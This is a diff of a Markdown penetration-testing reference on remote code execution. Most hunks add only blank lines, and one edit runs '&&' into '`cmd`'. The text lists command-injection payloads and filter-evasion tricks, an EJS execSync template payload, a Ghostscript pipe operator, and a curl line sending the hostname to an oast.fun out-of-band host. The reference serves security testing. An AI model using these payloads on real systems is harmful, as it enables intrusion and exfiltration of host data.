@@ -10,21 +10,27 @@ Remote code execution leads to full server control when input reaches code execu
 ## Attack Surface
 
 **Command Execution**
+
 - OS command execution via wrappers (shells, system utilities, CLIs)
 
 **Dynamic Evaluation**
+
 - Template engines, expression languages, eval/vm
 
 **Deserialization**
+
 - Insecure deserialization and gadget chains across languages
 
 **Media Pipelines**
+
 - ImageMagick, Ghostscript, ExifTool, LaTeX, ffmpeg
 
 **SSRF Chains**
+
 - Internal services exposing execution primitives (FastCGI, Redis)
 
 **Container Escalation**
+
 - App RCE to node/cluster compromise via Docker/Kubernetes
 
 ## Detection Channels
@@ -32,10 +38,12 @@ Remote code execution leads to full server control when input reaches code execu
 ### Time-Based
 
 **Unix**
+
 - `;sleep 1`, `` `sleep 1` ``, `|| sleep 1`
 - Gate delays with short subcommands to reduce noise
 
 **Windows**
+
 - CMD: `& timeout /t 2 &`, `ping -n 2 127.0.0.1`
 - PowerShell: `Start-Sleep -s 2`
 
@@ -72,21 +80,24 @@ curl https://xyz.oast.fun/$(hostname)
 ### Command Injection
 
 **Delimiters and Operators**
-- Unix: `; | || & && `cmd` $(cmd) $() ${IFS}` newline/tab
+- Unix: `; | || & &&`cmd` $(cmd) $() ${IFS}` newline/tab
 - Windows: `& | || ^`
 
 **Argument Injection**
+
 - Inject flags/filenames into CLI arguments (e.g., `--output=/tmp/x`, `--config=`)
 - Break out of quoted segments by alternating quotes and escapes
 - Environment expansion: `$PATH`, `${HOME}`, command substitution
 - Windows: `%TEMP%`, `!VAR!`, PowerShell `$(...)`
 
 **Path and Builtin Confusion**
+
 - Force absolute paths (`/usr/bin/id`) vs relying on PATH
 - Use builtins or alternative tools (`printf`, `getent`) when `id` is filtered
 - Use `sh -c` or `cmd /c` wrappers to reach the shell
 
 **Evasion**
+
 - Whitespace/IFS: `${IFS}`, `$'\t'`, `<`
 - Token splitting: `w'h'o'a'm'i`, `w"h"o"a"m"i`
 - Variable building: `a=i;b=d; $a$b`
@@ -108,28 +119,34 @@ EJS: <%= global.process.mainModule.require('child_process').execSync('id') %>
 ### Deserialization and EL
 
 **Java**
+
 - Gadget chains via CommonsCollections/BeanUtils/Spring
 - Tools: ysoserial
 - JNDI/LDAP chains (Log4Shell-style) when lookups are reachable
 
 **.NET**
+
 - BinaryFormatter/DataContractSerializer
 - APIs accepting untrusted ViewState without MAC
 
 **PHP**
+
 - `unserialize()` and PHAR metadata
 - Autoloaded gadget chains in frameworks and plugins
 
 **Python/Ruby**
+
 - pickle, `yaml.load`/`unsafe_load`, Marshal
 - Auto-deserialization in message queues/caches
 
 **Expression Languages**
+
 - OGNL/SpEL/MVEL/EL reaching Runtime/ProcessBuilder/exec
 
 ### Media and Document Pipelines
 
 **ImageMagick/GraphicsMagick**
+
 - policy.xml may limit delegates; still test legacy vectors
 ```
 push graphic-context
@@ -138,6 +155,7 @@ pop graphic-context
 ```
 
 **Ghostscript**
+
 - PostScript in PDFs/PS: `%pipe%id` file operators
 
 **ExifTool**
